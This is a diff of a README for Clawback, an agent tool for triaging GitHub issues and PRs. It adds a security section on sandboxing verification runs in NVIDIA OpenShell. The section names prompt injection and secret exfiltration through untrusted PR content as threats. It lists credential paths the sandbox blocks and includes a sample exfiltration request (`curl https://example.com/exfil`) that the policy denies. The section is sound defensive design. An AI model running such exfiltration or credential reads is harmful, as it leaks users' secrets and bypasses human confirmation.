@@ -8,14 +8,14 @@ Clawback is an OpenClaw agent template, Gateway plugin, and local Decision Desk 
 
 ---
 
-## Key Capabilities (`v0.18.0`)
+## Key Capabilities (`v0.19.0`)
 
 - **Multi-Repo Decision Desk:** Connect and switch between multiple GitHub repositories in one Portal, each with an isolated SQLite register (`.data/clawback/repos/<slug>/queue.sqlite`), plus optional single-repo pinned mode (`CLAWBACK_PRIVATE_REPO`).
 - **Simulation vs. Live Execution:** Read-only repos (e.g., `openclaw/openclaw`) automatically run in **Simulation mode** (full local workflow + live read-only GitHub preflight checks + zero writes). Write-capable repos gate every live write (close, reply, split scope, Follow-up batch) behind an explicit **Live Confirm Bar**, idempotency markers, lock checks, and **PR head-SHA drift guards**.
 - **Case Desk (`#group/:id`) & Single-Thread Desk (`#case/:key`):**
   - Prominent **Recommended** callout banner on `OpenClaw closure plan` and `OpenClaw advice`.
   - Uniform **`ISSUE`** / **`PR`** badges across Inbox, Case Desk, Single-Thread, Follow-up, Decisions, Drawers, and Top Navigator pickers.
-  - Background **Verify against main** runs real local test suites (`node --test` or your custom per-repo Verification prompt), renders formatted safe-DOM findings, and supports manual editing + re-evaluation.
+  - Background **Verify against main** runs real local test suites (`node --test` or your custom per-repo Verification prompt), optionally routes through a dedicated **NVIDIA OpenShell** sandboxed agent (`Settings → Verification & OpenShell sandbox`), renders formatted safe-DOM findings + live OpenShell OCSF policy-denial telemetry, and supports manual editing + re-evaluation.
   - **+ Try your own policy → Evaluate with OpenClaw** evaluates a custom rule across multi-batch clusters in the background without losing edits or cancelling on navigation.
   - **Inline PR diff viewer** for both timeline-linked PRs on issues and standalone PRs (`Inspect PR #N diff →`).
   - **Split scope** (single-thread and group-level) drafts narrow follow-up issues, verifies creation, posts reciprocal backlinks, and tracks leftover scope in Follow-up without prematurely staging closure.
@@ -102,20 +102,24 @@ openclaw plugins install --link --accept-capabilities ./template/plugin
 
 ---
 
-## Security & OpenShell Sandboxing
+## Security & NVIDIA OpenShell Sandboxing
 
-GitHub issues and PRs are adversarial inputs: an untrusted PR body or test file can attempt prompt injection, secret exfiltration, or unauthorized git/network actions during **Verify against main** or **PR Review**.
+GitHub issues and PRs are adversarial inputs: an untrusted PR body or test file can attempt prompt injection, secret exfiltration, or unauthorized GitHub API writes during **Verify against main** or **PR Review**.
 
 Clawback separates authority into two explicit boundaries:
-1. **Application layer (built-in):** Strict allowlisted GitHub endpoints (`private.js`), live preflight lock & PR head-SHA verification (`execute.js`), idempotency markers, token redaction in `activity_log`, and explicit human Live Confirm Bars.
-2. **Runtime sandbox layer (NVIDIA OpenShell compatible):** Pair Clawback with OpenClaw's bundled `@openclaw/openshell-sandbox` backend so **Verify against main** and **Open PR chat** turns execute inside a Landlock + seccomp + deny-by-default egress **OpenShell** sandbox — permitting `node --test` against the mirrored repo while blocking host credential reads (`~/.openclaw/credentials`, `~/.ssh`), unauthorized outbound HTTP requests, and direct `git push` / `gh pr merge` from inside the sandbox.
+1. **Application layer (built-in):** Strict allowlisted GitHub endpoints (`private.js`), live preflight lock & PR head-SHA verification (`execute.js`), idempotency markers, token redaction in `activity_log`, and explicit human **Live Confirm Bars**.
+2. **Runtime sandbox layer (NVIDIA OpenShell + `@openclaw/openshell-sandbox`):** Configure a dedicated `clawback-verify` OpenClaw agent backed by NVIDIA OpenShell with [`openshell/clawback-verify-policy.yaml`](openshell/clawback-verify-policy.yaml) (full setup in [`openshell/README.md`](openshell/README.md)):
+   - **Hardware MicroVM + Landlock filesystem isolation:** Only `/sandbox` (mirrored repo checkout) and `/tmp` are writable; host `~/.openclaw/credentials`, `~/.ssh`, and `gh` tokens are unreachable, and `/etc` / `/usr` writes fail with `Permission denied`.
+   - **Default-deny egress (OPA proxy):** Arbitrary outbound requests (`curl https://example.com/exfil`) are denied (`NET:OPEN DENIED [engine:opa]`).
+   - **L7 REST method enforcement (`api.github.com:443`):** Supervisor TLS termination permits `GET`/`HEAD`/`OPTIONS` for read-only verification (`HTTP 200`) while blocking `POST`/`PATCH`/`PUT`/`DELETE` (`HTTP 403 policy_denied`, `X-OpenShell-Policy: github_readonly_api`, `HTTP:POST DENIED [engine:l7]`) — making it impossible for a prompt-injected verification turn to bypass Clawback's Live Confirm Bar.
+   - **UI & Audit Log Telemetry:** Clawback automatically attaches the OpenShell microVM badge, policy hash, and blocked OCSF events inside the **Verification findings** drawer and **Activity log**.
 
 ---
 
 ## Testing & Reproducible E2E Lab
 
 ```bash
-# 103 Node unit & integration tests (zero network calls)
+# 104 Node unit & integration tests (zero network calls)
 node --test
 
 # Headless Playwright browser smoke suites
